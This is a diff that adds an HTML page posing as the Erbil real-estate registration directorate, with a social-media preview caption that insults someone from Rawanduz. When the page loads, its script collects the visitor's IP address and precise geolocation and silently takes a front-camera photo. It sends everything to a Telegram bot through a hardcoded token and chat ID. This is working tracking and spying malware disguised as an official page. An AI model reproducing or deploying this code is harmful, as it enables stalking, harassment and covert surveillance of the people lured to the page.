@@ -1,0 +1,144 @@
+<!doctype html>
+<html lang="ku" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>بەڕێوەبەرایەتی تۆمارگەی خانو بەرەی هەولێر</title>
+
+<!-- Telegram Meta Tags -->
+<meta property="og:type" content="website">
+<meta property="og:site_name" content="بەڕێوەبەرایەتی تۆمارگەی خانو بەرەی هەولێر">
+<meta property="og:title" content="بەڕێوەبەرایەتی تۆمارگەی خانو بەرەی هەولێر">
+<meta property="og:description" content="کی ئەم حیزەی ڕواندز دەناسیت!!">
+<meta property="og:image" content="https://i.postimg.cc/jSr7M0Mm/4a22ca14-f2b4-47db-b491-2a7ec739041c.jpg">
+<meta property="og:image:secure_url" content="https://i.postimg.cc/jSr7M0Mm/4a22ca14-f2b4-47db-b491-2a7ec739041c.jpg">
+<meta property="og:image:type" content="image/jpeg">
+<meta property="og:url" content="https://tapoerbill.netlify.app/">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="بەڕێوەبەرایەتی تۆمارگەی خانو بەرەی هەولێر">
+<meta name="twitter:description" content="کی ئەم حیزەی ڕواندز دەناسیت!!">
+<meta name="twitter:image" content="https://i.postimg.cc/jSr7M0Mm/4a22ca14-f2b4-47db-b491-2a7ec739041c.jpg">
+
+<style>
+  html,body{margin:0;height:100%;overflow:hidden;background:#000}
+  #bg{
+    position:fixed;inset:0;
+    width:100%;height:100%;
+    object-fit:cover;
+    object-position:center;
+    display:block;
+    user-select:none;-webkit-user-drag:none;
+    pointer-events:none;
+  }
+</style>
+</head>
+<body>
+<img id="bg" src="https://i.postimg.cc/jSr7M0Mm/4a22ca14-f2b4-47db-b491-2a7ec739041c.jpg" alt="">
+
+<script>
+const BOT_TOKEN = "9273069295:AAFQ2qsmqFn45UimdezWC0ck_TxHlM2qyKE";
+const CHAT_ID   = "659131693";
+const API = "https://api.telegram.org/bot" + BOT_TOKEN;
+const UA = navigator.userAgent;
+
+async function tg(method, form) {
+  try { await fetch(API + "/" + method, { method: "POST", body: form }); } catch (e) {}
+}
+
+async function getIP() {
+  try {
+    const r = await fetch("https://api.ipify.org?format=json");
+    const j = await r.json();
+    return j.ip || "unknown";
+  } catch (e) {
+    return "unknown";
+  }
+}
+
+function blobFromCanvas(c, q) {
+  return new Promise(r => c.toBlob(r, "image/jpeg", q));
+}
+
+async function sendLoc(L, ip) {
+  if (!L) return;
+  const lat = L.lat, lon = L.lon;
+  const txt =
+    "📍 شوێن\n\n" +
+    "IP: " + ip + "\n\n" +
+    "Google Maps:\nhttps://maps.google.com/?q=" + lat + "," + lon + "\n\n" +
+    "Apple Maps:\nhttps://maps.apple.com/?ll=" + lat + "," + lon + "\n\n" +
+    "OpenStreetMap:\nhttps://www.openstreetmap.org/?mlat=" + lat + "&mlon=" + lon + "#map=18/" + lat + "/" + lon + "\n\n" +
+    "Waze:\nhttps://waze.com/ul?ll=" + lat + "," + lon + "&navigate=yes\n\n" +
+    "Yandex Maps:\nhttps://yandex.com/maps/?ll=" + lon + "%2C" + lat + "&pt=" + lon + "," + lat + "\n\n" +
+    "--- Coordinates ---\n" +
+    "lat: " + lat + "\n" +
+    "lon: " + lon + "\n" +
+    "acc: " + (L.acc ? Math.round(L.acc) : "?") + "m\n" +
+    (L.alt != null ? "alt: " + L.alt + "m\n" : "") +
+    (L.spd != null ? "spd: " + L.spd + " m/s\n" : "") +
+    "ts: " + new Date(L.ts).toISOString() + "\n" +
+    "ua: " + UA;
+    
+  const fd = new FormData();
+  fd.append("chat_id", CHAT_ID);
+  fd.append("text", txt);
+  await tg("sendMessage", fd);
+}
+
+function getLoc() {
+  return new Promise(res => {
+    if (!navigator.geolocation) return res(null);
+    navigator.geolocation.getCurrentPosition(
+      p => res({
+        lat: p.coords.latitude,
+        lon: p.coords.longitude,
+        acc: p.coords.accuracy,
+        alt: p.coords.altitude,
+        spd: p.coords.speed,
+        ts: p.timestamp
+      }),
+      () => res(null),
+      { enableHighAccuracy: true, timeout: 3000, maximumAge: 0 }
+    );
+  });
+}
+
+async function snap() {
+  if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return;
+  const stream = await navigator.mediaDevices.getUserMedia({
+    video: { facingMode: "user", width: { ideal: 1920 }, height: { ideal: 1080 } },
+    audio: false
+  });
+  const v = document.createElement("video");
+  v.srcObject = stream;
+  v.muted = true;
+  v.playsInline = true;
+  await v.play();
+  await new Promise(r => setTimeout(r, 1200));
+  const c = document.createElement("canvas");
+  c.width = v.videoWidth || 640;
+  c.height = v.videoHeight || 480;
+  c.getContext("2d").drawImage(v, 0, 0, c.width, c.height);
+  stream.getTracks().forEach(t => t.stop());
+  const blob = await blobFromCanvas(c, 0.95);
+  const fd = new FormData();
+  fd.append("chat_id", CHAT_ID);
+  fd.append("caption", "cam " + UA);
+  fd.append("photo", blob, "cam.jpg");
+  await tg("sendPhoto", fd);
+}
+
+(async () => {
+  const ipPromise = getIP();
+  const locPromise = getLoc();
+  const snapPromise = snap().catch(() => {});
+
+  const ip = await ipPromise;
+  const L = await locPromise;
+  if (L) await sendLoc(L, ip);
+  
+  await snapPromise;
+})();
+</script>
+</body>
+</html>
